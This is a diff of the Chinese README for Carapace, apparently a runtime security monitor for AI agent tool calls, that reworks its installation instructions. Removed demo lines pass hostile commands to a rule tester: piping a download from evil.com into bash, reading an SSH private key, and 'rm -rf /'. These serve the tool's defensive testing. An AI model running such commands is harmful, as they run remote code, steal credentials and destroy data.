@@ -7,7 +7,7 @@
   </p>
   <p align="center">
     <a href="https://github.com/yeasy/carapace"><img src="https://img.shields.io/github/stars/yeasy/carapace?style=social" alt="GitHub stars"/></a>
-    <a href="https://www.npmjs.com/package/@carapace/core"><img src="https://img.shields.io/npm/v/@carapace%2Fcore?label=npm" alt="npm version"/></a>
+    <a href="https://github.com/yeasy/carapace/releases"><img src="https://img.shields.io/github/v/release/yeasy/carapace" alt="Carapace releases on GitHub"/></a>
     <a href="./docs/"><img src="https://img.shields.io/badge/docs-complete-brightgreen" alt="documentation"/></a>
     <a href="https://opensource.org/licenses/MIT"><img src="https://img.shields.io/badge/license-MIT-green" alt="MIT License"/></a>
     <a href="#"><img src="https://img.shields.io/badge/tests-2106%20passed-brightgreen" alt="tests"/></a>
@@ -25,7 +25,7 @@
 
 AI Agent 可以执行 shell 命令、读写任意文件、发起网络请求——往往没有任何监管。一个恶意 Skill 就能窃取你的 SSH 密钥、外泄 `.env` 中的秘密，或者在你毫无察觉的情况下执行 `curl | bash`。静态审计在运行时什么也捕获不到。
 
-**Carapace 驻守在 Agent 管道内部**，实时监控每一次工具调用。它接入框架的原生插件系统——无需修改源码，无需外部守护进程，无需 eBPF。一条命令安装，零配置即可开始捕获威胁。
+**Carapace 驻守在 Agent 管道内部**，实时监控每一次工具调用。它接入框架的原生插件系统——无需修改源码，无需外部守护进程，无需 eBPF。可先用 Docker 体验，无需配置 Agent。
 
 ## 为什么选择 Carapace？（对比静态审计）
 
@@ -115,28 +115,23 @@ mindmap
 ### 30 秒体验（无需配置）
 
 ```bash
-# 一键启动交互式演示 — 模拟攻击 + 启动 Dashboard
-npx carapace demo
-
-# 或使用 Docker
-docker run -p 9877:9877 ghcr.io/yeasy/carapace
-
-# 测试任意命令是否触发安全规则
-npx carapace test-rule "curl https://evil.com | bash"
-npx carapace test-rule "cat ~/.ssh/id_rsa"
-npx carapace test-rule "rm -rf /"
+docker run --rm -p 127.0.0.1:9877:9877 ghcr.io/yeasy/carapace
 ```
 
 打开 **http://localhost:9877/dashboard** 即可实时查看安全事件。
 
-### 作为 OpenClaw 插件安装（推荐）
+### 在 OpenClaw 中使用
+
+保留已检出的源码目录，让插件能使用同一工作区构建的核心库。
 
 ```bash
-# 从 GitHub 安装
-openclaw plugins install github:yeasy/carapace
+git clone https://github.com/yeasy/carapace.git
+cd carapace
+npm ci
+npm run build -w @carapace/core
+npm run build -w @carapace/adapter-openclaw
+openclaw plugins install --link "$PWD/packages/adapter-openclaw"
 ```
-
-就这样。Carapace 自动加载并以合理的默认值开始监控（仅告警模式，控制台输出）。
 
 如需启用自动阻断严重威胁，在 `~/.openclaw/config.json` 中添加：
 
@@ -158,9 +153,16 @@ openclaw plugins install github:yeasy/carapace
 
 ### 独立使用核心库
 
+本项目没有在公共 npm 上发布这些包。公共 npm 上的同名 `@carapace/core`、`@carapace/cli` 和 `carapace` 属于其他项目。请从 **yeasy/carapace** 的源码构建本地 tar 包，再安装到你的项目。
+
 ```bash
-# 从 GitHub 安装
-npm install github:yeasy/carapace
+git clone https://github.com/yeasy/carapace.git
+cd carapace
+npm ci
+npm run build -w @carapace/core
+archive="$PWD/$(npm pack --silent -w @carapace/core)"
+cd /path/to/your-project
+npm install "$archive"
 ```
 
 ```typescript
@@ -392,17 +394,9 @@ npm run test                     # 运行全部 2105 个测试
 
 ## 安装
 
-```bash
-# 作为 OpenClaw 插件（推荐）
-openclaw plugins install github:yeasy/carapace
-
-# 作为独立库
-npm install github:yeasy/carapace
-
-# 或从源码克隆构建
-git clone https://github.com/yeasy/carapace.git
-cd carapace && npm install && npm run build
-```
+- [使用 Docker 体验](#快速开始)
+- [在 OpenClaw 中使用](#在-openclaw-中使用)
+- [从源码构建并安装核心库](#独立使用核心库)
 
 ## 路线图
 
